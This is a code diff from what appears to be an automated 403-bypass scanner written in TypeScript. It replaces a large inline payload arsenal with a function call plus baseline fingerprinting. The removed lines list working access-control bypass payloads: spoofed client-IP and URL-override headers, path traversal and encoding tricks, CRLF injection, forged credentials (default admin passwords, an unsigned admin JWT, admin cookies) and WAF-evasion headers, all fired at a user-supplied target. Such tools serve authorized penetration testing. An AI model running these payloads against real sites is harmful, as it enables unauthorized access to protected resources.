-                        baseline = {
-                            bodyHash: quickHash(baseResp.body),
-                            contentLength: baseResp.length,
-                            statusCode: origStatus,
-                            title: parseTitle(baseResp.body),
-                            bodySnippet: baseResp.body.substring(0, 5000),
-                        };
+                    // ── BASELINE: target ──
+                    const baselineResponse = await rawHTTPRequest(targetUrlString, {
+                        method: 'GET',
+                        timeoutMs,
+                    });
+
+                    const originalStatusResolved = baselineResponse?.status || requestedStatus;
+                    const baseline: BaselineInfo = baselineResponse
+                        ? makeBaseline(baselineResponse)
+                        : { status: requestedStatus, length: 0, title: '', body: '', textTokens: new Set<string>() };
+
+                    // ── BASELINE: homepage ──
+                    const homepageResponse = await rawHTTPRequest(`${origin}/`, { method: 'GET', timeoutMs });
+                    const homepage = homepageResponse && homepageResponse.status === 200
+                        ? makeBaseline(homepageResponse)
+                        : null;
+
+                    // ── BASELINE: soft-404 page ──
+                    const notFoundPath = `/authunt-not-found-${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 8)}`;
+                    const notFoundResponse = await rawHTTPRequest(`${origin}${notFoundPath}`, { method: 'GET', timeoutMs });
+                    const notFound = notFoundResponse ? makeBaseline(notFoundResponse) : null;
+
+                    // ── BASELINE: login / auth page (if the target redirects) ──
+                    let authPage: BaselineInfo | null = null;
+                    if (baselineResponse && baselineResponse.status >= 300 && baselineResponse.status < 400 && baselineResponse.location) {
+                        try {
+                            const authUrl = new URL(baselineResponse.location, targetUrlString);
+                            if (authUrl.origin === origin) {
+                                const authResponse = await rawHTTPRequest(authUrl.toString(), { method: 'GET', timeoutMs });
+                                if (authResponse && authResponse.status === 200) authPage = makeBaseline(authResponse);
+                            }
+                        } catch { /* ignore invalid redirect */ }
                     }
 
-                    // ── HOMEPAGE BASELINE ──
-                    let homepageBaseline: BaselineInfo | null = null;
-                    const homeResp = await rawHTTPRequest(`${baseUrl}/`, 'GET', { 'User-Agent': defaultUA });
-                    if (homeResp && homeResp.status === 200) {
-                        homepageBaseline = {
-                            bodyHash: quickHash(homeResp.body),
-                            contentLength: homeResp.length,
-                            statusCode: homeResp.status,
-                            title: parseTitle(homeResp.body),
-                            bodySnippet: homeResp.body.substring(0, 5000),
-                        };
+                    send('progress', {
+                        phase: 'baseline_done',
+                        message: `Baseline: HTTP ${originalStatusResolved} (${baseline.length}B)${authPage ? ' | auth page fingerprinted' : ''}`,
+                        tested: 0,
+                        total: 0,
+                        originalStatus: originalStatusResolved,
+                    });
+
+                    // ── BUILD ARSENAL ──
+                    const allTests = buildTestCases(origin, pathname, search, cleanPath);
+
+                    const allowedPriorities: Record<string, number[]> = {
+                        fast: [1],
+                        balanced: [1, 2],
+                        deep: [1, 2, 3],
+                    };
+
+                    const allowedCategories = Array.isArray(categories) && categories.length > 0
+                        ? new Set(categories.map((category: string) => String(category).toLowerCase()))
+                        : null;
+
+                    const selectedTests = allTests
+                        .filter(test => allowedPriorities[mode].includes(test.priority))
+                        .filter(test => !allowedCategories || allowedCategories.has(test.category.toLowerCase()))
+                        .sort((a, b) => a.priority - b.priority);
+
+                    if (selectedTests.length === 0) {
+                        send('error', { error: 'No tests selected. Check the mode/category filter.' });
+                        controller.close();
+                        return;
                     }
 
-                    send('progress', { phase: 'baseline_done', message: `Baseline: HTTP ${origStatus} (${baseline.contentLength}B)`, tested: 0, total: 0, originalStatus: origStatus });
+                    send('progress', {
+                        phase: 'scanning',
+                        message: `Testing ${selectedTests.length} payloads (${mode} mode, ${new Set(selectedTests.map(test => test.category)).size} categories)...`,
+                        tested: 0,
+                        total: selectedTests.length,
+                        found: 0,
+                    });
 
-                    // ── BUILD TEST CASES (Expert-Level Arsenal) ──
-                    const allTests: TestCase[] = [];
+                    // ── EXECUTE ──
+                    const concurrencyLimit = Math.max(1, Math.min(Number(concurrency) || 24, 40));
+                    const perRequestTimeout = Math.max(1000, Math.min(Number(timeoutMs) || 5000, 10000));
+                    const overallDeadline = Date.now() + Math.max(10000, Math.min(Number(deadlineMs) || 45000, 55000));
 
-                    // ═══════════════════════════════════════════
-                    // 1. IP SPOOFING (Comprehensive header matrix)
-                    // ═══════════════════════════════════════════
-                    const ips = ['127.0.0.1', '127.0.0.2', '0.0.0.0', 'localhost', '10.0.0.1', '::1', '0x7f.0x0.0x0.0x1', '2130706433', '8.8.8.8', '192.168.1.1', '172.16.0.1'];
-                    const spoofHeaders = [
-                        'X-Forwarded-For', 'X-Real-IP', 'X-Client-IP', 'X-Remote-IP', 'X-Remote-Addr',
-                        'True-Client-IP', 'Cluster-Client-IP', 'X-Originating-IP', 'Client-IP',
-                        'CF-Connecting-IP', 'Fastly-Client-IP', 'X-Azure-ClientIP', 'X-ProxyUser-Ip',
-                    ];
-                    for (const ip of ips) {
-                        for (const h of spoofHeaders) {
-                            allTests.push({ technique: `${h}: ${ip}`, category: 'IP Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { [h]: ip, 'User-Agent': defaultUA } });
-                        }
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 2. URL OVERRIDE & HOST OVERRIDE HEADERS
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'X-Original-URL', category: 'URL Override', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Original-URL': cleanPath, 'User-Agent': defaultUA } },
-                        { technique: 'X-Rewrite-URL', category: 'URL Override', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Rewrite-URL': cleanPath, 'User-Agent': defaultUA } },
-                        { technique: 'X-Rewrite-URL + Host Override', category: 'URL Override', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Rewrite-URL': cleanPath, 'Host': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Original-URL + X-Forwarded-For', category: 'URL Override', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Original-URL': cleanPath, 'X-Forwarded-For': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Custom-IP-Authorization', category: 'IP Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Custom-IP-Authorization': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Host: 127.0.0.1', category: 'Host Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Host': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Host: 127.0.0.1', category: 'Host Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Host': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Host: localhost', category: 'Host Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Host': 'localhost', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Server: 127.0.0.1', category: 'Host Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Server': '127.0.0.1', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 3. HOP-BY-HOP HEADER SMUGGLING (Strip proxy headers)
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Hop-by-Hop: Strip X-Forwarded-For', category: 'Header Smuggling', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Connection': 'X-Forwarded-For, close', 'X-Forwarded-For': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'Hop-by-Hop: Strip Authorization', category: 'Header Smuggling', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Connection': 'X-Real-IP, close', 'X-Real-IP': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'Hop-by-Hop: Strip X-Forwarded-Host', category: 'Header Smuggling', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Connection': 'X-Forwarded-Host, close', 'X-Forwarded-Host': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'Hop-by-Hop: Keep-Alive override', category: 'Header Smuggling', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Connection': 'keep-alive', 'X-Forwarded-For': '127.0.0.1', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 4. PATH MANIPULATION (Classic + Advanced)
-                    // ═══════════════════════════════════════════
-                    const p = cleanPath.replace(/\/+$/, '');
-                    const file = p.split('/').pop() || '';
-                    const dir = p.substring(0, p.length - file.length);
-
-                    const paths = [
-                        // Basic trailing/leading variations
-                        `${p}/`, `${p}//`, `${p}///`, `${p}/.`, `${p}/./`, `${p}/..;/`, `${p}..;/`, `${p};/`, `${p};`,
-                        // Whitespace & null byte injection
-                        `${p}%20`, `${p}%20/`, `${p}%09`, `${p}%09/`, `${p}%00`, `${p}%0A`, `${p}%0D`, `${p}%0D%0A`,
-                        // Fragment & query smuggling
-                        `${p}%23`, `${p}%3F`, `${p}?`, `${p}??`, `${p}?anything`, `${p}#`, `${p}?#`,
-                        // URL encoding of slashes
-                        p.replace(/\//g, '%2f'), p.replace(/\//g, '%252f'),
-                        // Full-width slash (Unicode)
-                        p.replace(/\//g, '%EF%BC%8F'),
-                        // Traversal with encoding
-                        `${dir}..%2f${file}`, `${dir}..%252f${file}`,
-                        `/%2e${p}`, `/%2e%2e${p}`, `/%2f..${p}`, `/%252e%252e${p}`,
-                        // Extension append (content-type confusion)
-                        `${p}.json`, `${p}.html`, `${p}.css`, `${p}.js`, `${p}.xml`, `${p}.txt`,
-                        `${p}.php`, `${p}.asp`, `${p}.aspx`, `${p}.jsp`,
-                        // Wildcard & special chars
-                        `${p}/*`, `${p}~`, `${p}::$DATA`,
-                        // Tomcat/Spring semicolon path param
-                        `${p}/..;/`, `${p}/..;/..;/`,
-                        // Relative traversal
-                        `${dir}../${file}`, `${dir}./${file}`,
-                        // Zero-width space
-                        `${p}%E2%80%8B`,
-                        // Case manipulation (Nginx/Apache case-sensitivity bypass)
-                        '/' + p.slice(1).split('/').map((x: string) => x.charAt(0).toUpperCase() + x.slice(1)).join('/'),
-                        '/' + p.slice(1).toUpperCase(),
-                        '/' + p.slice(1).toLowerCase(),
-                        // Triple encoding
-                        `${p}%252e%252e/`, `${p}%25252e%25252e/`,
-                        // Overlong UTF-8 (bypasses single-decode WAFs)
-                        `${p}%c0%af`, `${p}%c1%9c`, `${p}%e0%80%af`,
-                        // Double slash at various positions
-                        `//${p.slice(1)}`, `${p}//`, `/${p.slice(1)}//`,
-                        // Backslash (IIS/Windows-specific)
-                        p.replace(/\//g, '\\'),
-                        p.replace(/\//g, '%5c'),
-                        // Dot variations
-                        `${p}%2e`, `${p}%2e/`, `/.%2e${p}`,
-                    ];
-
-                    for (const variant of [...new Set(paths)]) {
-                        allTests.push({ technique: `Path: ${variant}`, category: 'Path Manipulation', url: `${baseUrl}`, pathOverride: variant, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 5. UNICODE NORMALIZATION BYPASS (gobypass403-inspired)
-                    // ═══════════════════════════════════════════
-                    const segments = p.slice(1).split('/').filter(Boolean);
-                    if (segments.length > 0) {
-                        const lastSeg = segments[segments.length - 1];
-                        const prefix = segments.length > 1 ? '/' + segments.slice(0, -1).join('/') : '';
-
-                        // Full-width Unicode equivalents of ASCII chars
-                        const unicodeReplacements: Array<{ name: string; path: string }> = [
-                            { name: 'Full-width slash ／', path: p.replace(/\//g, '\uFF0F') },
-                            { name: 'Fullwidth dot ．', path: p.replace(/\./g, '\uFF0E') },
-                            // Per-char Unicode substitution of first segment char
-                            { name: `Unicode char ＀ prefix`, path: `${prefix}/\uFF00${lastSeg.slice(1)}` },
-                        ];
-                        // Overlong UTF-8 sequences for '/' (%c0%af = / in overlong)
-                        unicodeReplacements.push(
-                            { name: 'Overlong / (%c0%af)', path: p.replace(/\//g, '%c0%af') },
-                            { name: 'Overlong / (%e0%80%af)', path: p.replace(/\//g, '%e0%80%af') },
-                            { name: 'Overlong . (%c0%ae)', path: `${prefix}/%c0%ae%c0%ae/${lastSeg}` },
-                        );
-
-                        for (const { name, path: uniPath } of unicodeReplacements) {
-                            allTests.push({ technique: `Unicode: ${name}`, category: 'Unicode Normalization', url: `${baseUrl}`, pathOverride: uniPath, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                        }
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 6. SEMICOLON INJECTION (Tomcat/Spring/Jetty specific)
-                    // ═══════════════════════════════════════════
-                    const semicolonPaths = [
-                        `/.;${p}`,           // Jetty path param bypass
-                        `/;${p}`,            // Bare semicolon prefix
-                        `${p};.css`,         // Extension after semicolon (Spring Security)
-                        `${p};.js`,
-                        `${p};.html`,
-                        `${p};foo=bar`,      // Arbitrary path param
-                        `${p};jsessionid=none`, // JSESSIONID path param
-                        `/.;/${p.slice(1)}`, // Jetty specific
-                        `/;/${p.slice(1)}`,  // Bare semicolon segment
-                    ];
-                    for (const sp of [...new Set(semicolonPaths)]) {
-                        allTests.push({ technique: `Semicolon: ${sp}`, category: 'Semicolon Injection', url: `${baseUrl}`, pathOverride: sp, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 7. SUB-PATH FUZZING (Child endpoint discovery)
-                    // ═══════════════════════════════════════════
-                    const subPaths = [
-                        'index', 'login', 'dashboard', 'config', 'settings', 'api',
-                        'index.html', 'index.php', 'index.jsp', 'default.asp',
-                        '.', '..', 'home', 'main', 'portal', 'panel', 'console',
-                    ];
-                    for (const sub of subPaths) {
-                        allTests.push({ technique: `Sub-path: ${p}/${sub}`, category: 'Sub-path Fuzzing', url: `${baseUrl}`, pathOverride: `${p}/${sub}`, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 8. HTTP METHODS & METHOD OVERRIDE
-                    // ═══════════════════════════════════════════
-                    const methods = ['POST', 'PUT', 'PATCH', 'DELETE', 'HEAD', 'OPTIONS', 'TRACE', 'TRACK', 'CONNECT'];
-                    for (const m of methods) {
-                        allTests.push({ technique: `Method: ${m}`, category: 'HTTP Method', url: `${baseUrl}${cleanPath}`, method: m, headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    allTests.push(
-                        { technique: 'X-HTTP-Method-Override: PUT', category: 'Method Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-HTTP-Method-Override': 'PUT', 'User-Agent': defaultUA } },
-                        { technique: 'X-HTTP-Method: POST', category: 'Method Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-HTTP-Method': 'POST', 'User-Agent': defaultUA } },
-                        { technique: 'X-Method-Override: PATCH', category: 'Method Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Method-Override': 'PATCH', 'User-Agent': defaultUA } },
-                        { technique: 'X-HTTP-Method-Override: GET (via POST)', category: 'Method Override', url: `${baseUrl}${cleanPath}`, method: 'POST', headers: { 'X-HTTP-Method-Override': 'GET', 'Content-Length': '0', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 9. USER-AGENT FUZZING
-                    // ═══════════════════════════════════════════
-                    const agents = [
-                        { name: 'Googlebot', ua: 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)' },
-                        { name: 'Bingbot', ua: 'Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)' },
-                        { name: 'curl', ua: 'curl/8.5.0' },
-                        { name: 'wget', ua: 'Wget/1.21.4' },
-                        { name: 'Mobile Safari', ua: 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1' },
-                        { name: 'Empty UA', ua: '' },
-                        { name: 'FacebookBot', ua: 'facebookexternalhit/1.1 (+http://www.facebook.com/externalhit_uatext.php)' },
-                        { name: 'Twitterbot', ua: 'Twitterbot/1.0' },
-                    ];
-                    for (const { name, ua } of agents) {
-                        allTests.push({ technique: `UA: ${name}`, category: 'User-Agent', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'User-Agent': ua } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 10. PROTOCOL & CONTENT NEGOTIATION
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Content-Length: 0 + POST', category: 'Protocol', url: `${baseUrl}${cleanPath}`, method: 'POST', headers: { 'Content-Length': '0', 'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': defaultUA } },
-                        { technique: 'Accept: application/json', category: 'Content Negotiation', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Accept': 'application/json', 'User-Agent': defaultUA } },
-                        { technique: 'Accept: text/plain', category: 'Content Negotiation', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Accept': 'text/plain', 'User-Agent': defaultUA } },
-                        { technique: 'Accept: application/xml', category: 'Content Negotiation', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Accept': 'application/xml', 'User-Agent': defaultUA } },
-                        { technique: 'Content-Type: application/json + POST', category: 'Protocol', url: `${baseUrl}${cleanPath}`, method: 'POST', headers: { 'Content-Type': 'application/json', 'Content-Length': '2', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 11. PROTOCOL OVERRIDE HEADERS
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'X-Forwarded-Proto: https', category: 'Protocol Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Proto': 'https', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Proto: http', category: 'Protocol Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Proto': 'http', 'User-Agent': defaultUA } },
-                        { technique: 'Front-End-Https: on', category: 'Protocol Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Front-End-Https': 'on', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-SSL: on', category: 'Protocol Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-SSL': 'on', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Scheme: https', category: 'Protocol Override', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Scheme': 'https', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 12. REFERER SPOOFING (Same-origin + Internal)
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Referer: same-origin admin', category: 'Header Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Referer': `${baseUrl}/admin`, 'User-Agent': defaultUA } },
-                        { technique: 'Referer: same-origin root', category: 'Header Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Referer': `${baseUrl}/`, 'User-Agent': defaultUA } },
-                        { technique: 'Referer: localhost', category: 'Header Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Referer': 'http://localhost/', 'User-Agent': defaultUA } },
-                        { technique: 'Referer: same-origin target', category: 'Header Spoofing', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Referer': `${baseUrl}${cleanPath}`, 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 13. MULTI-HEADER COMBINATIONS (Stacked bypasses)
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'XFF + X-Real-IP + True-Client', category: 'Multi-Header Combo', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-For': '127.0.0.1', 'X-Real-IP': '127.0.0.1', 'True-Client-IP': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'XFF + X-Forwarded-Host + Referer', category: 'Multi-Header Combo', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-For': '127.0.0.1', 'X-Forwarded-Host': 'localhost', 'Referer': `${baseUrl}/`, 'User-Agent': defaultUA } },
-                        { technique: 'All IP headers + X-Original-URL', category: 'Multi-Header Combo', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Original-URL': cleanPath, 'X-Forwarded-For': '127.0.0.1', 'X-Real-IP': '127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-Rewrite-URL + XFF + Googlebot UA', category: 'Multi-Header Combo', url: `${baseUrl}/`, method: 'GET', headers: { 'X-Rewrite-URL': cleanPath, 'X-Forwarded-For': '127.0.0.1', 'User-Agent': 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)' } },
-                        { technique: 'POST + X-Original-URL + Content-Length: 0', category: 'Multi-Header Combo', url: `${baseUrl}/`, method: 'POST', headers: { 'X-Original-URL': cleanPath, 'Content-Length': '0', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 14. CACHE BUSTING (Bypass cached 403 responses)
-                    // ═══════════════════════════════════════════
-                    const ts = Date.now();
-                    allTests.push(
-                        { technique: `Cache-bust: ?_=${ts}`, category: 'Cache Busting', url: `${baseUrl}${cleanPath}?_=${ts}`, method: 'GET', headers: { 'Cache-Control': 'no-cache', 'Pragma': 'no-cache', 'User-Agent': defaultUA } },
-                        { technique: `Cache-bust: ?cb=${Math.random().toString(36).slice(2)}`, category: 'Cache Busting', url: `${baseUrl}${cleanPath}?cb=${Math.random().toString(36).slice(2)}`, method: 'GET', headers: { 'Cache-Control': 'no-store, max-age=0', 'User-Agent': defaultUA } },
-                        { technique: 'If-None-Match: force-revalidate', category: 'Cache Busting', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'If-None-Match': '"0"', 'Cache-Control': 'no-cache', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 15. CRLF INJECTION (Header splitting / response smuggling)
-                    // ═══════════════════════════════════════════
-                    const crlfPaths = [
-                        `${p}%0d%0aX-Injected:%20header`,
-                        `${p}%0d%0a%0d%0a<html>`,
-                        `${p}%0aHost:%20localhost`,
-                        `${p}%0d%0aContent-Length:%200`,
-                        `${p}%0d%0aLocation:%20/`,
-                        `${p}%23%0d%0a`,
-                    ];
-                    for (const cp of crlfPaths) {
-                        allTests.push({ technique: `CRLF: ${cp.slice(0, 60)}`, category: 'CRLF Injection', url: `${baseUrl}`, pathOverride: cp, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 16. AUTH HEADER FORGERY (Internal/admin auth simulation)
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Authorization: Basic admin:admin', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Basic YWRtaW46YWRtaW4=', 'User-Agent': defaultUA } },
-                        { technique: 'Authorization: Basic admin:password', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Basic YWRtaW46cGFzc3dvcmQ=', 'User-Agent': defaultUA } },
-                        { technique: 'Authorization: Basic admin:', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Basic YWRtaW46', 'User-Agent': defaultUA } },
-                        { technique: 'Authorization: Bearer null', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Bearer null', 'User-Agent': defaultUA } },
-                        { technique: 'Authorization: Bearer undefined', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Bearer undefined', 'User-Agent': defaultUA } },
-                        { technique: 'Authorization: Bearer {"admin":true}', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Authorization': 'Bearer eyJhZG1pbiI6dHJ1ZX0=', 'User-Agent': defaultUA } },
-                        { technique: 'X-Auth-Token: admin', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Auth-Token': 'admin', 'User-Agent': defaultUA } },
-                        { technique: 'X-API-Key: admin', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-API-Key': 'admin', 'User-Agent': defaultUA } },
-                        { technique: 'Cookie: admin=true', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Cookie': 'admin=true; role=admin; is_admin=1', 'User-Agent': defaultUA } },
-                        { technique: 'Cookie: jwt=eyJ bypass', category: 'Auth Forgery', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Cookie': 'jwt=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJhZG1pbiI6dHJ1ZX0.', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 17. RANGE / IF-RANGE HEADER ABUSE (Partial content bypass)
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Range: bytes=0-0', category: 'Range Abuse', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Range': 'bytes=0-0', 'User-Agent': defaultUA } },
-                        { technique: 'Range: bytes=0-4096', category: 'Range Abuse', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Range': 'bytes=0-4096', 'User-Agent': defaultUA } },
-                        { technique: 'Range: bytes=0-', category: 'Range Abuse', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Range': 'bytes=0-', 'User-Agent': defaultUA } },
-                        { technique: 'If-Range: invalid-date', category: 'Range Abuse', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'If-Range': 'Thu, 01 Jan 2099 00:00:00 GMT', 'Range': 'bytes=0-', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 18. PORT / PROXY CONFUSION
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'X-Forwarded-Port: 443', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Port': '443', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Port: 80', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Port': '80', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Port: 4443', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Port': '4443', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Port: 8443', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Port': '8443', 'User-Agent': defaultUA } },
-                        { technique: 'X-Forwarded-Port: 8080', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Forwarded-Port': '8080', 'User-Agent': defaultUA } },
-                        { technique: 'Via: 1.1 127.0.0.1', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Via': '1.1 127.0.0.1', 'User-Agent': defaultUA } },
-                        { technique: 'X-ProxyUser-Ip: 127.0.0.1', category: 'Port Confusion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-ProxyUser-Ip': '127.0.0.1', 'User-Agent': defaultUA } },
-                    );
-
-                    // ═══════════════════════════════════════════
-                    // 19. API VERSIONING / ALTERNATE ROUTES
-                    // ═══════════════════════════════════════════
-                    const apiVersionPaths = [
-                        `/v1${p}`, `/v2${p}`, `/v3${p}`,
-                        `/api${p}`, `/api/v1${p}`, `/api/v2${p}`,
-                        `/internal${p}`, `/private${p}`, `/debug${p}`,
-                        `/old${p}`, `/new${p}`, `/staging${p}`, `/test${p}`, `/dev${p}`,
-                        `/rest${p}`, `/graphql${p}`,
-                        `${p}.bak`, `${p}.old`, `${p}.orig`, `${p}.save`, `${p}.swp`, `${p}~`,
-                        `${p}.1`, `${p}.2`, `${p}_backup`,
-                    ];
-                    for (const ap of apiVersionPaths) {
-                        allTests.push({ technique: `Route: ${ap}`, category: 'API Versioning', url: `${baseUrl}`, pathOverride: ap, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    // ═══════════════════════════════════════════
-                    // 20. WAF BYPASS VIA CONTENT-TYPE CONFUSION
-                    // ═══════════════════════════════════════════
-                    allTests.push(
-                        { technique: 'Content-Type: multipart/form-data', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'POST', headers: { 'Content-Type': 'multipart/form-data; boundary=----', 'Content-Length': '0', 'User-Agent': defaultUA } },
-                        { technique: 'Content-Type: text/xml', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'POST', headers: { 'Content-Type': 'text/xml', 'Content-Length': '0', 'User-Agent': defaultUA } },
-                        { technique: 'Transfer-Encoding: chunked', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Transfer-Encoding': 'chunked', 'User-Agent': defaultUA } },
-                        { technique: 'Transfer-Encoding: identity', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Transfer-Encoding': 'identity', 'User-Agent': defaultUA } },
-                        { technique: 'X-Requested-With: XMLHttpRequest', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'X-Requested-With': 'XMLHttpRequest', 'User-Agent': defaultUA } },
-                        { technique: 'Origin: null (sandbox)', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Origin': 'null', 'User-Agent': defaultUA } },
-                        { technique: 'Origin: same-origin', category: 'WAF Evasion', url: `${baseUrl}${cleanPath}`, method: 'GET', headers: { 'Origin': baseUrl, 'X-Requested-With': 'XMLHttpRequest', 'User-Agent': defaultUA } },
-                    );
-
